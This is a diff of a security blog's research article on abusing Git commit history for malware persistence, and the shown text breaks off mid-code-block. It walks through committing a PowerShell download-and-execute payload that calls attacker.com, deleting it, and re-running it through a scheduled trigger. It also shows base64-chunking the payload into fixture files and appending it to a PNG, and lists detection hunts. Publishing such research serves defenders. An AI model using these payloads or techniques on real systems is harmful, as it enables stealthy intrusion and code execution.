@@ -1,35 +1,24 @@
-﻿<!DOCTYPE html>
+<!doctype html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Using Git Commits as a Persistence Mechanism | Chicken0248</title>
-    <meta name="description" content="Exploring how Git version control can be weaponized as a persistence mechanism, hiding malicious payloads in commit history, steganography techniques, multi-file payload splitting, and detection strategies for defenders." />
-    <meta property="og:type" content="article" />
-    <meta property="og:site_name" content="Chicken0248" />
-    <meta property="og:url" content="https://chicken0248.fyi/research/git-commits-persistence/" />
-    <meta property="og:title" content="Using Git Commits as a Persistence Mechanism" />
-    <meta property="og:description" content="Exploring how Git version control can be weaponized as a persistence mechanism, hiding malicious payloads in commit history, steganography techniques, multi-file payload splitting, and detection strategies for defenders." />
-    <meta property="og:image" content="https://chicken0248.fyi/assets/research/git-commits-persistence/cover.png" />
-    <meta name="twitter:card" content="summary_large_image" />
-    <meta name="twitter:site" content="@Chicken_0248" />
-    <meta name="twitter:title" content="Using Git Commits as a Persistence Mechanism" />
-    <meta name="twitter:description" content="Exploring how Git version control can be weaponized as a persistence mechanism, hiding malicious payloads in commit history, steganography techniques, multi-file payload splitting, and detection strategies for defenders." />
-    <meta name="twitter:image" content="https://chicken0248.fyi/assets/research/git-commits-persistence/cover.png" />
-    <link rel="canonical" href="https://chicken0248.fyi/research/git-commits-persistence/" />
-    <link rel="icon" href="/chicken0248.png" type="image/png">
-    <link rel="preconnect" href="https://fonts.googleapis.com">
-    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-    <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
-    <script crossorigin src="https://unpkg.com/react@18/umd/react.production.min.js"></script>
-    <script crossorigin src="https://unpkg.com/react-dom@18/umd/react-dom.production.min.js"></script>
-    <script src="https://unpkg.com/@babel/standalone@7.29.2/babel.min.js"></script>
-    <script src="https://unpkg.com/lucide@1.14.0/dist/umd/lucide.min.js"></script>
-    <link rel="stylesheet" href="/themes/soc.css">
-    <script src="/themes/soc-theme.js"></script>
-    <script src="/themes/soc-nav.js"></script>
-    <script src="/themes/soc-components.js"></script>
-    <script type="application/ld+json">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Using Git Commits as a Persistence Mechanism · Chicken0248</title>
+<meta name="description" content="Exploring how version control systems can be weaponized to hide payloads in commit history.">
+<meta property="og:type" content="article" />
+<meta property="og:site_name" content="Chicken0248" />
+<meta property="og:url" content="https://chicken0248.fyi/research/git-commits-persistence/" />
+<meta property="og:title" content="Using Git Commits as a Persistence Mechanism" />
+<meta property="og:description" content="Exploring how Git version control can be weaponized as a persistence mechanism, hiding malicious payloads in commit history, steganography techniques, multi-file payload splitting, and detection strategies for defenders." />
+<meta property="og:image" content="https://chicken0248.fyi/assets/research/git-commits-persistence/cover.png" />
+<meta name="twitter:card" content="summary_large_image" />
+<meta name="twitter:site" content="@Chicken_0248" />
+<meta name="twitter:title" content="Using Git Commits as a Persistence Mechanism" />
+<meta name="twitter:description" content="Exploring how Git version control can be weaponized as a persistence mechanism, hiding malicious payloads in commit history, steganography techniques, multi-file payload splitting, and detection strategies for defenders." />
+<meta name="twitter:image" content="https://chicken0248.fyi/assets/research/git-commits-persistence/cover.png" />
+<link rel="canonical" href="https://chicken0248.fyi/research/git-commits-persistence/" />
+<link rel="icon" href="/chicken0248.png" type="image/png">
+<script type="application/ld+json">
     {
       "@context": "https://schema.org",
       "@type": "BlogPosting",
@@ -55,479 +44,197 @@
       "dateModified": "2026-01-08"
     }
     </script>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700&amp;family=JetBrains+Mono:wght@500;700&amp;display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/assets/css/site.css">
+<script src="/assets/js/site.js" defer></script>
 </head>
 <body>
-    <a href="#main-content" class="sr-only focus:not-sr-only focus:absolute focus:top-4 focus:left-4 focus:z-[100] focus:bg-white focus:px-4 focus:py-2 focus:rounded-lg focus:shadow-lg focus:text-blue-600 focus:font-semibold">Skip to content</a>
-    <noscript>
-        <style>body{font-family:system-ui,sans-serif;display:flex;align-items:center;justify-content:center;min-height:100vh;margin:0}</style>
-        <div style="text-align:center;padding:2rem"><h1>JavaScript required</h1><p>This site requires JavaScript to display content.</p><a href="https://chicken0248.fyi">chicken0248.fyi</a></div>
-    </noscript>
-    <div id="root"></div>
-    <script type="text/babel">
-        const { useState, useEffect, useRef } = React;
+<a class="skip" href="#main">Skip to content</a>
+<div class="progress" aria-hidden="true"></div>
+<header class="dark hero-band">
+  <div class="glow glow-article" aria-hidden="true"></div>
+  <div class="wrap">
+    <header class="site-header">
+      <a class="brand" href="/">Chicken0248<span>.</span></a>
+      <div class="header-right">
+        <nav class="navlinks" aria-label="Main"><a href="/reports/index.html">Reports</a><a href="/research/index.html" aria-current="page">Research</a><a href="/reviews/index.html">Reviews</a><a href="/#labs">Labs</a><a href="/#certifications">Certifications</a></nav>
+        <a class="btn btn-ink" href="mailto:mr.warawut@chicken0248.fyi">Contact</a>
+        <details class="menu">
+          <summary class="icon-btn" aria-label="Menu"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M3 6h18v2H3zm0 5h18v2H3zm0 5h18v2H3z"/></svg></summary>
+          <nav class="menu-panel" aria-label="Main (mobile)"><a href="/reports/index.html">Reports</a><a href="/research/index.html" aria-current="page">Research</a><a href="/reviews/index.html">Reviews</a><a href="/#labs">Labs</a><a href="/#certifications">Certifications</a></nav>
+        </details>
+      </div>
+    </header>
+    <div class="art-hero">
+      <nav class="crumbs" aria-label="Breadcrumb"><a href="/">Home</a> / <a href="/research/index.html">Research</a> / <span aria-current="page">Git Commits</span></nav>
+      <div class="kind"><span class="pill pill-ink">RESEARCH</span><span class="pill pill-dark">Red Teaming</span><span class="pill pill-tlp">TLP:CLEAR</span></div>
+      <h1>Using Git Commits as a Persistence Mechanism</h1>
+      <p class="dek">Exploring how version control systems can be weaponized to hide payloads in commit history</p>
+      <div class="art-meta"><span><b>January 8, 2026</b></span><span>7 min read</span><span>Chicken0248</span></div>
+    </div>
+  </div>
+</header>
+<main id="main">
+<div class="cover-band"><div class="wrap"><figure class="cover"><img src="/assets/research/git-commits-persistence/cover.png" alt="Using Git Commits as a Persistence Mechanism" width="1200" height="630"></figure></div></div>
+<div class="wrap">
+  <div class="art-body">
+    <article class="prose">
+<details class="toc-mobile"><summary>On this page</summary><ol><li><a href="#introduction">Introduction</a></li><li><a href="#how-it-works">How This Attack Works</a></li><li><a href="#technical-background">Technical Background</a></li><li><a href="#poc">Proof of Concept</a></li><li><a href="#hiding-multi-file">Hiding Payload into Multiple Files</a></li><li><a href="#steganography">Hiding Payload in an Image File (Steganography)</a></li><li><a href="#detection">Detection Opportunities</a></li><li><a href="#conclusion">Conclusion</a></li></ol></details>
 
-        const { SocClock, Icon, Section, CodeBlock, Img: ImgBase , ThemeToggle, KeyTakeaways } = window.SocComponents;
-        const Img = (props) => <ImgBase base={IMG} {...props} />;
+<aside class="takeaways" aria-labelledby="kt"><p class="lbl" id="kt">Key takeaways</p><ul><li>The payload is committed, then removed in a later commit. It sits in git history while the working files look clean, so file scans and antivirus miss it.</li><li>A trigger script (scheduled task, WMI subscription, service or Run key) runs git checkout to the malicious commit hash, executes the payload, then checks out back to the clean commit.</li><li>Payloads can be split into base64 chunks hidden in test or config files, or appended to a PNG, so nothing in the repo looks like a loader.</li><li>Hunt with git log --diff-filter=D, and look for git checkout to a commit hash followed by PowerShell in Sysmon Event ID 1 or Security 4688.</li><li>Git commands other than push or pull should make no network connections, so unexpected traffic during git operations is a strong abuse indicator.</li></ul></aside>
+<section id="introduction" aria-labelledby="introduction-h">
+<h2 id="introduction-h"><span class="num">01</span>Introduction</h2>
+<p>This article explores how <strong>Git can be abused as a persistence mechanism</strong>. The goal is to understand how attackers could weaponize version control workflows to hide malicious changes, revert states, or automate re-deployment of backdoored code, and how defenders can detect such activity.</p><p>This idea randomly appeared while about to sleep, but the more I looked into it, the more fascinating it became. Let&#x27;s explore how this experiment went and how you could develop more stealthy techniques from it.</p><figure><img src="/assets/research/git-commits-persistence/img-01.png" alt="Git persistence concept overview" loading="lazy"><figcaption>Overview: Using Git history to hide malicious payloads</figcaption></figure>
+</section>
 
-        const SubSection = ({ title, children }) => (
-            <div style={{display:'flex',flexDirection:'column',gap:'10px'}}>
-                <h3 className="res-subsection">{title}</h3>
-                {children}
-            </div>
-        );
+<section id="how-it-works" aria-labelledby="how-it-works-h">
+<h2 id="how-it-works-h"><span class="num">02</span>How This Attack Works</h2>
+<h3 id="the-basic-idea">The Basic Idea</h3><p>Here&#x27;s the scenario: an attacker gains write access to a Git repository (through compromised credentials, a supply chain attack, or an insider threat). Then they can:</p><ol><li>Commit malicious code to the repo</li><li>Delete that malicious code in the next commit (looks clean now)</li><li>Use Git commands to jump back to the malicious commit whenever they want</li><li>Execute whatever&#x27;s there, then jump back to the clean commit</li></ol><p>This makes everything look normal to developers who don&#x27;t regularly check commit history, they won&#x27;t be aware of the malicious commit at all.</p><h3 id="why-this-is-nasty">Why This is Nasty</h3><ul><li>Your malicious payload lives in git history but <strong>not in the actual current files</strong></li><li>Antivirus and file scans won&#x27;t catch it because it&#x27;s not &quot;there&quot; right now</li><li>CI/CD pipelines might execute the code during automated checkouts</li><li>It&#x27;s all using normal git features, so it looks like legitimate activity</li></ul>
+</section>
 
-        const Callout = ({ type = "info", children }) => {
-            const icons = { info: "Info", warning: "AlertTriangle", tip: "Lightbulb" };
-            const cols  = { info: 'var(--soc-cy)', warning: 'var(--soc-am)', tip: 'var(--soc-gn)' };
-            return (
-                <div className={`res-callout ${type}`}>
-                    <span className="res-callout-icon"><Icon name={icons[type]} className="w-4 h-4" style={{color:cols[type]}} /></span>
-                    <div>{children}</div>
-                </div>
-            );
-        };
+<section id="technical-background" aria-labelledby="technical-background-h">
+<h2 id="technical-background-h"><span class="num">03</span>Technical Background</h2>
+<h3 id="how-git-actually-works">How Git Actually Works</h3><p>Git stores the complete history of all commits for versioning. Even when you delete files and commit that deletion, the files don&#x27;t actually disappear from git, they&#x27;re just removed from the current version you&#x27;re looking at. But git still keeps them in history, and you can go back anytime to grab them.</p><p>You can access old commits (and deleted files) through:</p><ul><li>Commit hashes, <code>git checkout &lt;hash&gt;</code></li><li>Going back X commits, <code>git checkout HEAD~2</code></li><li>Branch names, <code>git checkout feature-branch</code></li></ul><div class="callout callout-key"><b>Key point</b><p>Git never really &quot;deletes&quot; anything, it just hides it from your current view. This is great for developers but also perfect for hiding malicious payloads.</p></div><h3 id="commands-we-ll-use">Commands We&#x27;ll Use</h3><pre class="has-copy"><span class="code-label">bash</span><code># See all your commits
+git log --oneline
 
-        const Table = ({ headers, rows }) => (
-            <div className="res-table-wrap">
-                <table className="res-table">
-                    <thead><tr>{headers.map((h, i) => <th key={i}>{h}</th>)}</tr></thead>
-                    <tbody>{rows.map((row, i) => (
-                        <tr key={i}>{row.map((cell, j) => <td key={j} dangerouslySetInnerHTML={{ __html: cell }}></td>)}</tr>
-                    ))}</tbody>
-                </table>
-            </div>
-        );
+# Jump to a specific old commit
+git checkout &lt;commit-hash&gt;
 
-        const B = ({ children }) => <strong>{children}</strong>;
-        const C = ({ children }) => <code className="res-c">{children}</code>;
+# Go back to where you were before
+git checkout -</code></pre><figure><img src="/assets/research/git-commits-persistence/img-02.jpg" alt="High-level attack diagram" loading="lazy"><figcaption>High-level diagram: commit, delete, trigger persistence</figcaption></figure><figure><img src="/assets/research/git-commits-persistence/img-03.png" alt="Sequence diagram" loading="lazy"><figcaption>Sequence diagram of the attack flow</figcaption></figure>
+</section>
 
-        const IMG = '/assets/research/' + window.location.pathname.split('/').filter(p => p && p !== 'index.html').pop();
+<section id="poc" aria-labelledby="poc-h">
+<h2 id="poc-h"><span class="num">04</span>Proof of Concept</h2>
+<h3 id="setting-things-up">Setting Things Up</h3><pre class="has-copy"><span class="code-label">bash</span><code># Make a new repository
+mkdir git_persistence_poc
+cd git_persistence_poc
+git init
 
-        const App = () => {
-            const tocItems = [
-                { id: 'introduction', label: 'Introduction', icon: 'BookOpen' },
-                { id: 'how-it-works', label: 'How This Attack Works', icon: 'Cpu' },
-                { id: 'technical-background', label: 'Technical Background', icon: 'GitBranch' },
-                { id: 'poc', label: 'Proof of Concept', icon: 'FlaskConical' },
-                { id: 'hiding-multi-file', label: 'Hiding in Multiple Files', icon: 'Files' },
-                { id: 'steganography', label: 'Hiding via Steganography', icon: 'Image' },
-                { id: 'detection', label: 'Detection Opportunities', icon: 'ShieldCheck' },
-                { id: 'conclusion', label: 'Conclusion', icon: 'CheckCircle' },
-            ];
+# Set up your git identity
+git config --global user.email &quot;you@example.com&quot;
+git config --global user.name &quot;Your Name&quot;</code></pre><h3 id="step-1-create-legitimate-files">Step 1, Create Legitimate Files</h3><pre class="has-copy"><span class="code-label">bash</span><code># Create some normal files
+echo &quot;# Project Documentation&quot; &gt; README.md
+echo &quot;print(&#x27;Hello World&#x27;)&quot; &gt; app.py
 
-            return (
-                <div style={{background:'var(--soc-bg)',minHeight:'100vh'}}>
-                    <nav className="soc-tb" aria-label="Site navigation">
-                        <div className="soc-tb-row">
-                            <a href="/" className="soc-live" style={{textDecoration:"none",color:"inherit"}}>UPLINK</a>
-                            <div className="soc-crumb hidden md:flex">
-                                <a href="/" style={{color:'var(--soc-ink3)',textDecoration:'none'}}>SOC</a>
-                                <span>/</span>
-                                <a href="/" style={{color:'var(--soc-ink3)',textDecoration:'none'}}>OPERATOR.PROFILE</a>
-                                <span>/</span>
-                                <a href="/research/index.html" style={{color:'var(--soc-ink3)',textDecoration:'none'}}>RESEARCH</a>
-                                <span>/</span>
-                                <b>GIT.COMMITS.PERSISTENCE</b>
-                            </div>
-                            <div style={{flex:1}} />
-                            <span className="sev cyan hidden md:inline-flex"><span className="dot"></span>TLP:CLEAR</span>
-                            <span className="sev red hidden md:inline-flex"><span className="dot"></span>RED TEAMING</span>
-                            <span className="hidden md:block"><SocClock /></span><ThemeToggle />
-                        </div>
-                    </nav>
+# Commit them
+git add .
+git commit -m &quot;Initial commit with project files&quot;</code></pre><h3 id="step-2-add-the-malicious-file-hidden-in-noise">Step 2, Add the Malicious File (Hidden in Noise)</h3><p>The stealthy approach: slip the malicious payload in a pile of legitimate-looking files. When someone reviews a 30-file commit, they see package updates, new test files, config changes, and they won&#x27;t carefully review every single file.</p><pre class="has-copy"><span class="code-label">bash</span><code># Create legitimate-looking files
+echo &#x27;{&quot;dependencies&quot;: {&quot;express&quot;: &quot;^4.18.0&quot;}}&#x27; &gt; package.json
+echo &#x27;node_modules/&#x27; &gt; .gitignore
+mkdir tests
+echo &#x27;import unittest&#x27; &gt; tests/test_app.py
 
-                    <main id="main-content" className="soc-article animate-fadeIn">
+# Slip in the malicious file among all these changes
+echo &#x27;powershell -ep bypass -c &quot;iwr http://attacker.com/payload.exe -o C:\users\public\p.exe;Start-Process C:\users\public\p.exe&quot;&#x27; &gt; scripts/postinstall.ps1
 
-                        <div className="res-cover">
-                            <img src={`${IMG}/cover.png`} alt="Using Git Commits as a Persistence Mechanism" />
-                            <div className="res-cover-overlay" />
-                            <div className="res-cover-content">
-                                <h1 className="res-cover-title">Using Git Commits as a Persistence Mechanism</h1>
-                                <div className="res-cover-badges">
-                                    <span className="sev cyan"><span className="dot"></span>January 8, 2026</span>
-                                    <span className="sev red"><span className="dot"></span>Red Teaming</span>
-                                </div>
-                            </div>
-                        </div>
+# Commit everything together
+git add .
+git commit -m &quot;Add project dependencies, update configs, add test suite&quot;</code></pre><h3 id="step-3-delete-it-and-look-clean">Step 3, Delete It and Look Clean</h3><pre class="has-copy"><span class="code-label">bash</span><code># Remove the malicious file along with other cleanup (looks intentional)
+git rm -r tests/ scripts/ config.yaml
+git commit -m &quot;Clean up old test files and unused scripts&quot;
 
-                        <div className="res-meta-grid">
-                            <div><div className="res-meta-lbl">Author</div><div className="res-meta-val">Chicken0248</div></div>
-                            <div><div className="res-meta-lbl">Published</div><div className="res-meta-val">January 8, 2026</div></div>
-                            <div><div className="res-meta-lbl">Originally on</div><a href="https://medium.com/@chaoskist/using-git-commits-as-a-persistence-mechanism-c44a0ee22068" target="_blank" rel="noopener noreferrer" className="res-meta-link">Medium ↗</a></div>
-                            <div><div className="res-meta-lbl">Category</div><div className="res-meta-val" style={{color:'var(--soc-cy)'}}>Red Teaming</div></div>
-                        </div>
+# The repo now looks totally clean, but the payload still exists in git history</code></pre><h3 id="step-4-find-the-malicious-commit-hash">Step 4, Find the Malicious Commit Hash</h3><pre class="has-copy"><span class="code-label">bash</span><code># Check commit history
+git log --oneline
 
-                        {/* Key takeaways (TL;DR fallback from listing JSON; pass items={[...]} for real takeaways) */}
-                        <KeyTakeaways items={[
-                            'The payload is committed, then removed in a later commit. It sits in git history while the working files look clean, so file scans and antivirus miss it.',
-                            'A trigger script (scheduled task, WMI subscription, service or Run key) runs git checkout to the malicious commit hash, executes the payload, then checks out back to the clean commit.',
-                            'Payloads can be split into base64 chunks hidden in test or config files, or appended to a PNG, so nothing in the repo looks like a loader.',
-                            'Hunt with git log --diff-filter=D, and look for git checkout to a commit hash followed by PowerShell in Sysmon Event ID 1 or Security 4688.',
-                            'Git commands other than push or pull should make no network connections, so unexpected traffic during git operations is a strong abuse indicator.',
-                        ]} />
+# List all files in that commit
+git show --name-only &lt;commit_hash&gt;</code></pre><h3 id="step-5-trigger-the-persistence">Step 5, Trigger the Persistence</h3><p>Create a trigger script that jumps to the malicious commit, runs it, then jumps back to the clean commit. This script can be triggered via scheduled tasks, login scripts, WMI event subscriptions, services, or registry Run keys.</p><pre class="has-copy"><span class="code-label">batch</span><code>@echo off
+cd C:\path\to\git_persistence_poc
 
-                        <div className="res-toc" style={{marginTop:'20px',marginBottom:'24px'}}>
-                            <div className="res-toc-title">// TABLE OF CONTENTS</div>
-                            <div className="res-toc-grid">
-                                {tocItems.map((item, i) => (
-                                    <a key={item.id} href={`#${item.id}`} className="res-toc-item">
-                                        <span className="res-toc-num">{String(i+1).padStart(2,'0')}.</span>
-                                        <Icon name={item.icon} className="w-3.5 h-3.5" style={{color:'var(--soc-ink4)',flexShrink:0}} />
-                                        <span>{item.label}</span>
-                                    </a>
-                                ))}
-                            </div>
-                        </div>
+REM Jump to the malicious commit
+git checkout &lt;commit_hash&gt;
 
-                        {/* ═══════════ INTRODUCTION ═══════════ */}
-                                                <Section id="introduction" title="Introduction" icon="BookOpen">
-                                                    <p className="text-gray-700 leading-relaxed">
-                                                        This article explores how <B>Git can be abused as a persistence mechanism</B>. The goal is to understand how attackers could weaponize version control workflows to hide malicious changes, revert states, or automate re-deployment of backdoored code, and how defenders can detect such activity.
-                                                    </p>
-                                                    <p className="text-gray-700 leading-relaxed">
-                                                        This idea randomly appeared while about to sleep, but the more I looked into it, the more fascinating it became. Let's explore how this experiment went and how you could develop more stealthy techniques from it.
-                                                    </p>
-                                                    <Img src="img-01.png" alt="Git persistence concept overview" caption="Overview: Using Git history to hide malicious payloads" />
-                                                </Section>
-                        
-                                                {/* ═══════════ HOW IT WORKS ═══════════ */}
-                                                <Section id="how-it-works" title="How This Attack Works" icon="Cpu">
-                                                    <SubSection title="The Basic Idea">
-                                                        <p className="text-gray-700 leading-relaxed">
-                                                            Here's the scenario: an attacker gains write access to a Git repository (through compromised credentials, a supply chain attack, or an insider threat). Then they can:
-                                                        </p>
-                                                        <ol className="list-decimal list-outside ml-5 space-y-2 text-gray-700">
-                                                            <li>Commit malicious code to the repo</li>
-                                                            <li>Delete that malicious code in the next commit (looks clean now)</li>
-                                                            <li>Use Git commands to jump back to the malicious commit whenever they want</li>
-                                                            <li>Execute whatever's there, then jump back to the clean commit</li>
-                                                        </ol>
-                                                        <p className="text-gray-700 leading-relaxed">
-                                                            This makes everything look normal to developers who don't regularly check commit history, they won't be aware of the malicious commit at all.
-                                                        </p>
-                                                    </SubSection>
-                        
-                                                    <SubSection title="Why This is Nasty">
-                                                        <ul className="list-disc list-outside ml-5 space-y-2 text-gray-700">
-                                                            <li>Your malicious payload lives in git history but <B>not in the actual current files</B></li>
-                                                            <li>Antivirus and file scans won't catch it because it's not "there" right now</li>
-                                                            <li>CI/CD pipelines might execute the code during automated checkouts</li>
-                                                            <li>It's all using normal git features, so it looks like legitimate activity</li>
-                                                        </ul>
-                                                    </SubSection>
-                                                </Section>
-                        
-                                                {/* ═══════════ TECHNICAL BACKGROUND ═══════════ */}
-                                                <Section id="technical-background" title="Technical Background" icon="GitBranch">
-                                                    <SubSection title="How Git Actually Works">
-                                                        <p className="text-gray-700 leading-relaxed">
-                                                            Git stores the complete history of all commits for versioning. Even when you delete files and commit that deletion, the files don't actually disappear from git, they're just removed from the current version you're looking at. But git still keeps them in history, and you can go back anytime to grab them.
-                                                        </p>
-                                                        <p className="text-gray-700 leading-relaxed">
-                                                            You can access old commits (and deleted files) through:
-                                                        </p>
-                                                        <ul className="list-disc list-outside ml-5 space-y-1 text-gray-700">
-                                                            <li>Commit hashes, <C>git checkout &lt;hash&gt;</C></li>
-                                                            <li>Going back X commits, <C>git checkout HEAD~2</C></li>
-                                                            <li>Branch names, <C>git checkout feature-branch</C></li>
-                                                        </ul>
-                                                        <Callout type="tip">
-                                                            <p>Git never really "deletes" anything, it just hides it from your current view. This is great for developers but also perfect for hiding malicious payloads.</p>
-                                                        </Callout>
-                                                    </SubSection>
-                        
-                                                    <SubSection title="Commands We'll Use">
-                                                        <CodeBlock language="bash">
-                        {`# See all your commits
-                        git log --oneline
-                        
-                        # Jump to a specific old commit
-                        git checkout <commit-hash>
-                        
-                        # Go back to where you were before
-                        git checkout -`}
-                                                        </CodeBlock>
-                                                        <Img src="img-02.jpg" alt="High-level attack diagram" caption="High-level diagram: commit, delete, trigger persistence" />
-                                                        <Img src="img-03.png" alt="Sequence diagram" caption="Sequence diagram of the attack flow" />
-                                                    </SubSection>
-                                                </Section>
-                        
-                                                {/* ═══════════ POC ═══════════ */}
-                                                <Section id="poc" title="Proof of Concept" icon="FlaskConical">
-                                                    <SubSection title="Setting Things Up">
-                                                        <CodeBlock language="bash">
-                        {`# Make a new repository
-                        mkdir git_persistence_poc
-                        cd git_persistence_poc
-                        git init
-                        
-                        # Set up your git identity
-                        git config --global user.email "you@example.com"
-                        git config --global user.name "Your Name"`}
-                                                        </CodeBlock>
-                                                    </SubSection>
-                        
-                                                    <SubSection title="Step 1, Create Legitimate Files">
-                                                        <CodeBlock language="bash">
-                        {`# Create some normal files
-                        echo "# Project Documentation" > README.md
-                        echo "print('Hello World')" > app.py
-                        
-                        # Commit them
-                        git add .
-                        git commit -m "Initial commit with project files"`}
-                                                        </CodeBlock>
-                                                    </SubSection>
-                        
-                                                    <SubSection title="Step 2, Add the Malicious File (Hidden in Noise)">
-                                                        <p className="text-gray-700 leading-relaxed">
-                                                            The stealthy approach: slip the malicious payload in a pile of legitimate-looking files. When someone reviews a 30-file commit, they see package updates, new test files, config changes, and they won't carefully review every single file.
-                                                        </p>
-                                                        <CodeBlock language="bash">
-                        {`# Create legitimate-looking files
-                        echo '{"dependencies": {"express": "^4.18.0"}}' > package.json
-                        echo 'node_modules/' > .gitignore
-                        mkdir tests
-                        echo 'import unittest' > tests/test_app.py
-                        
-                        # Slip in the malicious file among all these changes
-                        echo 'powershell -ep bypass -c "iwr http://attacker.com/payload.exe -o C:\\users\\public\\p.exe;Start-Process C:\\users\\public\\p.exe"' > scripts/postinstall.ps1
-                        
-                        # Commit everything together
-                        git add .
-                        git commit -m "Add project dependencies, update configs, add test suite"`}
-                                                        </CodeBlock>
-                                                    </SubSection>
-                        
-                                                    <SubSection title="Step 3, Delete It and Look Clean">
-                                                        <CodeBlock language="bash">
-                        {`# Remove the malicious file along with other cleanup (looks intentional)
-                        git rm -r tests/ scripts/ config.yaml
-                        git commit -m "Clean up old test files and unused scripts"
-                        
-                        # The repo now looks totally clean, but the payload still exists in git history`}
-                                                        </CodeBlock>
-                                                    </SubSection>
-                        
-                                                    <SubSection title="Step 4, Find the Malicious Commit Hash">
-                                                        <CodeBlock language="bash">
-                        {`# Check commit history
-                        git log --oneline
-                        
-                        # List all files in that commit
-                        git show --name-only <commit_hash>`}
-                                                        </CodeBlock>
-                                                    </SubSection>
-                        
-                                                    <SubSection title="Step 5, Trigger the Persistence">
-                                                        <p className="text-gray-700 leading-relaxed">
-                                                            Create a trigger script that jumps to the malicious commit, runs it, then jumps back to the clean commit. This script can be triggered via scheduled tasks, login scripts, WMI event subscriptions, services, or registry Run keys.
-                                                        </p>
-                                                        <CodeBlock language="batch">
-                        {`@echo off
-                        cd C:\\path\\to\\git_persistence_poc
-                        
-                        REM Jump to the malicious commit
-                        git checkout <commit_hash>
-                        
-                        REM Run the payload
-                        powershell -ep bypass -File scripts\\postinstall.ps1
-                        
-                        REM Jump back to previous commit
-                        git checkout -`}
-                                                        </CodeBlock>
-                                                        <Img src="img-04.png" alt="PoC in action - scheduled task trigger" caption="Scheduled task triggering the Git persistence mechanism" />
-                                                    </SubSection>
-                                                </Section>
-                        
-                                                {/* ═══════════ HIDING MULTI-FILE ═══════════ */}
-                                                <Section id="hiding-multi-file" title="Hiding Payload into Multiple Files" icon="Files">
-                                                    <p className="text-gray-700 leading-relaxed">
-                                                        For remote repositories (GitHub, GitLab, Codeberg), every commit is permanently visible and easy to audit. A more evasive approach: <B>split your payload into multiple encoded chunks</B> and hide them across several files. Each piece looks harmless individually.
-                                                    </p>
-                        
-                                                    <SubSection title="Approach 1: In-Repository Reconstruction Script">
-                                                        <p className="text-gray-700 leading-relaxed">
-                                                            Commit both the encoded payload fragments <B>and</B> a helper script that locates, decodes, merges, and executes them. Easy to automate, but the reconstruction logic is visible to code reviewers.
-                                                        </p>
-                                                    </SubSection>
-                        
-                                                    <SubSection title="Approach 2: External Reconstruction Script (Stealthier)">
-                                                        <p className="text-gray-700 leading-relaxed">
-                                                            Only put the encoded payload chunks in git commits. The reconstruction script lives on the target machine you already control. Other developers see random data, no "merge and run" script in the repository.
-                                                        </p>
-                                                        <Img src="img-05.jpg" alt="External reconstruction script diagram" caption="Approach 2: Payload chunks in repo, reconstruction script on target machine" />
-                                                        <CodeBlock language="powershell">
-                        {`# Split and encode payload
-                        $payload = 'IEX(New-Object Net.WebClient).DownloadString("http://attacker.com/shell.ps1")'
-                        $chunk1 = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($payload.Substring(0, 25)))
-                        $chunk2 = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($payload.Substring(25, 25)))
-                        $chunk3 = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($payload.Substring(50)))`}
-                                                        </CodeBlock>
-                                                        <p className="text-gray-700 leading-relaxed">
-                                                            Hide each chunk in different "test files" committed to the repo:
-                                                        </p>
-                                                        <CodeBlock language="json">
-                        {`// tests/fixtures/test_data_1.json
-                        {
-                          "test_case": "edge_case_1",
-                          "expected": "success",
-                          "metadata": "<base64-chunk-1>"
-                        }
-                        
-                        // config/build_settings.yaml
-                        version: 2.1
-                        build:
-                          cache_key: "<base64-chunk-3>"
-                          timeout: 300`}
-                                                        </CodeBlock>
-                                                        <p className="text-gray-700 leading-relaxed">
-                                                            The reconstruction script (lives on the compromised machine, <B>not in git</B>):
-                                                        </p>
-                                                        <CodeBlock language="powershell">
-                        {`# C:\\ProgramData\\SystemUpdater\\updater.ps1
-                        cd C:\\path\\to\\git_persistence_poc
-                        
-                        # Extract chunks from git
-                        $chunk1 = (git show HEAD:tests/fixtures/test_data_1.json | ConvertFrom-Json).metadata
-                        $chunk2 = (git show HEAD:tests/fixtures/test_data_2.json | ConvertFrom-Json).metadata
-                        $chunk3 = (git show HEAD:config/build_settings.yaml | Select-String "cache_key").Line.Split('"')[1]
-                        
-                        # Decode and reconstruct
-                        $decoded1 = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($chunk1))
-                        $decoded2 = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($chunk2))
-                        $decoded3 = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($chunk3))
-                        $fullPayload = $decoded1 + $decoded2 + $decoded3
-                        
-                        # Execute
-                        IEX $fullPayload`}
-                                                        </CodeBlock>
-                                                    </SubSection>
-                                                </Section>
-                        
-                                                {/* ═══════════ STEGANOGRAPHY ═══════════ */}
-                                                <Section id="steganography" title="Hiding Payload in an Image File (Steganography)" icon="Image">
-                                                    <p className="text-gray-700 leading-relaxed">
-                                                        There's a rising surge of threat actors hiding base64-encoded loaders within images. With this method, you don't need to delete anything to create a "clean" stage, but your steganography technique must render the image properly to attract less attention.
-                                                    </p>
-                                                    <p className="text-gray-700 leading-relaxed">
-                                                        Embedding into a PNG works well since appending data at the end won't affect how the file renders:
-                                                    </p>
-                                                    <CodeBlock language="powershell">
-                        {`$payload = 'IEX(New-Object Net.WebClient).DownloadString("http://attacker.com/shell.ps1")'
-                        $encoded = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($payload))
-                        
-                        $image = "banner.png"
-                        $embedded = "<PAYLOAD_START>" + $encoded + "<PAYLOAD_END>"
-                        
-                        $bytes = [System.Text.Encoding]::UTF8.GetBytes($embedded)
-                        $stream = [System.IO.File]::Open($image, 'Append')
-                        $stream.Write($bytes, 0, $bytes.Length)
-                        $stream.Close()`}
-                                                    </CodeBlock>
-                                                    <p className="text-gray-700 leading-relaxed">
-                                                        Extraction and execution command:
-                                                    </p>
-                                                    <CodeBlock language="powershell">
